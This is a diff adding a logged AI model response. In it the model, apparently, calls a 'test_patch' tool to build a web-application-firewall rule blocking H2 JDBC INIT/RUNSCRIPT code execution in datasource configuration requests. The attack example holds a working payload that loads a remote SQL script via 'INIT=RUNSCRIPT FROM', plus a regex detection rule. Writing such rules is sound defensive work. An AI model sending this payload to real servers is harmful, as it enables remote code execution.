@@ -1,0 +1,114 @@
+{
+ "request_sha256": "ed5a4dfbf5bd94423c1dd40d63ac79b70a9c5b4b700afeba951ead7083721410",
+ "model_requested": "gemini-3.5-flash-lite",
+ "response": {
+  "candidates": [
+   {
+    "content": {
+     "parts": [
+      {
+       "functionCall": {
+        "name": "test_patch",
+        "args": {
+         "spec": {
+          "vuln_class": "other",
+          "surface_scope": "global_middleware",
+          "input_locations": [
+           "json_body"
+          ],
+          "methods": [
+           "POST",
+           "PUT"
+          ],
+          "attacker_inputs": "Datasource configuration JSON with jdbc parameter containing H2 INIT= or RUNSCRIPT via POST/PUT requests",
+          "legitimate_traffic": "Legitimate datasource configurations for MySQL, PostgreSQL, Oracle, etc. without database initialization script execution commands.",
+          "capability": "Execute arbitrary code via H2 JDBC connection INIT parameter.",
+          "invariant": "Datasource JDBC connection strings must not contain database initialization script execution commands (INIT, RUNSCRIPT)."
+         },
+         "attack_examples": [
+          {
+           "body": "{\"type\":\"h2\",\"name\":\"test\",\"configuration\":\"{\\\"jdbc\\\":\\\"jdbc:h2:mem:testdb;TRACE_LEVEL_SYSTEM_OUT=3;INIT=RUNSCRIPT FROM 'http://127.0.0.1/poc.sql'\\\",\\\"driver\\\":\\\"org.h2.Driver\\\"}\"}",
+           "headers": [
+            {
+             "name": "X-DE-TOKEN",
+             "value": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1aWQiOjEsIm9pZCI6MX0.invalid_signature"
+            }
+           ],
+           "method": "POST",
+           "target": "/api/datasource/validate",
+           "content_type": "application/json"
+          }
+         ],
+         "rules": [
+          {
+           "methods": [
+            "POST",
+            "PUT"
+           ],
+           "rationale": "Block database configuration requests containing H2 INIT= or RUNSCRIPT parameters in request body.",
+           "conditions": [
+            {
+             "value": "init\\s*=|runscript",
+             "target": "REQUEST_BODY",
+             "transforms": [
+              "urlDecodeUni",
+              "lowercase"
+             ],
+             "operator": "rx"
+            }
+           ],
+           "path": "/",
+           "path_match": "any"
+          }
+         ],
+         "benign_examples": [
+          {
+           "content_type": "application/json",
+           "target": "/api/datasource/validate",
+           "headers": [
+            {
+             "name": "X-DE-TOKEN",
+             "value": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1aWQiOjEsIm9pZCI6MX0.valid_signature"
+            }
+           ],
+           "method": "POST",
+           "body": "{\"type\":\"mysql\",\"name\":\"test\",\"configuration\":\"{\\\"jdbc\\\":\\\"jdbc:mysql://localhost:3306/test\\\",\\\"driver\\\":\\\"com.mysql.jdbc.Driver\\\"}\"}"
+          }
+         ]
+        },
+        "id": "call_220336971182994285"
+       },
+       "thoughtSignature": "Es8LCswLAVjVB3tRugo/BaXpbSoFhVEkNiNw4qlZVZ5DDwyj0eL55NnTE+3+EtQdEFKxMcKXoHH0R1/LXo9xTdfl1RoSG5p1CiFws3O6DLEqtAHqRpy8WwYO26ZqKnxPI+9vTgUdP9sB1/9N7o4skrBHc7B7NG5ZbV+Wq9iRPNXqSPhxm/rE7IBw2hEExs21YJwCM8uh1B3VOqmly5FTGs5TmC0egWwKLb6Ri3Mp3Di4W8nv1jwvq7aPAdZxtnmJXiCYUWbpua3lN6CMpFWVVLpy8NUvL1fEFAg3vu+bln8gk7XWDBrZB75kYqSfqtaYS+PT54I0WkoHPfnSePWHvCgQmAeGmAqNNC1gpABk7rImpWJXHjfSrozWWm/R1ogjrf6P5aI+YVD2EMrja7b+kNllzekrsOS/O3DMevrD3krH546qgmTaIDJ1MJ212M6HlJOYHrqFGdn2T1l/rTyTl+QgsLqsvqneeM6V2TkorzB8BeHjJybSJPMtFYh54seQRW8eKERrJYOGkrxuVdZ3KtU3Y5k609W21qCjNg8zuppgGVQ7BpA3MrUBFnh+53kvDav+GJ2EVg/rUgSrXW7FHreO6d+nd0yMCyW+3gKMeyMOOEFtj8aOxYAQAqxeO+rtu9g4TXi5z2WOp03eQLzwwltGA/AYjlTnn2tfqvzH211Fd7y+DAQSeQoc7tD7x9LMwhwWW9NQH9U1MAP4t067aU8n7LrtabyZ4k89UpTiUt/BalzsteprvDNyM2lHQFeSA/Yg+GKFXcRshhs67EJBKuH403PZ1rJ/KLiUl2n9ezYMN2PiniT2yUCgo+7U/FCpMft1ci++7oVVzA8NkQDr4Bf9Dg6Tx1d9/V6Bj28PoGQkQrJqYzIBlTpvEWOgtSX3/GW8+P14jL+zrZO2USmcWNuOjuPXJR65dMK9GN5CoGTFgKg/zM98lh8LNSdcuj9iUugyjS69LYU6kREv+5bVmg7WjDQ7Xxzcz0KLChNBJZDADwe49nrI1oH200RR/66qeDUeLGk7yRYn1Jx2dRtLjSUa/RLN063qSVzW8Ln9JgHfYxZWzwPrR5eOE1IFGtkKs1aBxWI9oeZQnE37bIvSP0ZVkwPuJy09Bud95mEBb+vp4A0X9zHB5L33xx/dFoXq4SsHQvKLFXFDQ6uVM61HTZEylNZWOyMwsncYnn/0PBogMLeawM/0qpybIFVGp0PJegmTCNsFh+uIPVILGl5Pzbgr27JO85VtgZe5lIfZg7MlJiWsJ7PcTywkZ5VNttIYGHyY+T/2kiguYPkDM/xEzSNF51j/JhhmZoYNKfBjbE80uU0/K1AqbviZb8Y6AxOkMw4mZTjVpsA/uJ49eNDA2nonWh1z3kIq+/ScD96pmf7LVYnwv433EprA/uK00JplZKbyRHhtYHgRX5+IoViL+xck/iNK49v2cgXczuUQoeW6GVu1Bi+uA7YQWXsulVZRWBGj7S9rvLqo6d20lwn3qMwo3PGReDO8e1BG9OOn4VkNRTaqkttzh/f+zi561d+kR184l2RZMW29yzVyOU+hFLak+q6Ai1c865+8JDxymvrwDPhVakyBQpParvTyYYTjYhR3kjPZJ/+GUzV2tzCpwjg5rlqTMUkAeJNoGOfspGA7UgwyXxOAsNWAZoT7hF/T8/JHMB58TDm61L/+uxvOtDlnQ4r+s4TMyB5X2X9n/qk2Y8JRSCUHaaGWvJODYUAJVBeAy/WDBagu90so2HtyqkvmNeRzdpryfgGgEoKzSC5ClfJReUpswE2N6rF7whe0GtjsIpCiL7u7JjKHRQwlY3JDGZHB16ef2Wc1dps9TNMbkS3zl966CvDe/K1X12HXEm1vF6yPwllXGIDqWYLAob4379m5eZTfBuZDWCWdMyx7PS/T1uXER6YX5QoLddAALlpcuV3QvjYRixqn0zkAZJ2Eyz0PbZXUyjomuH7UXUrxSxrmMndD//5weeBM950LrSM="
+      }
+     ],
+     "role": "model"
+    },
+    "finishReason": "STOP",
+    "index": 0,
+    "finishMessage": "Model generated function call(s)."
+   }
+  ],
+  "usageMetadata": {
+   "promptTokenCount": 12223,
+   "candidatesTokenCount": 540,
+   "totalTokenCount": 13135,
+   "cachedContentTokenCount": 10182,
+   "promptTokensDetails": [
+    {
+     "modality": "TEXT",
+     "tokenCount": 12223
+    }
+   ],
+   "cacheTokensDetails": [
+    {
+     "modality": "TEXT",
+     "tokenCount": 10182
+    }
+   ],
+   "thoughtsTokenCount": 372,
+   "serviceTier": "standard"
+  },
+  "modelVersion": "gemini-3.5-flash-lite",
+  "responseId": "qEsUa_XrGfjMvdIP6LyG-A8"
+ }
+}
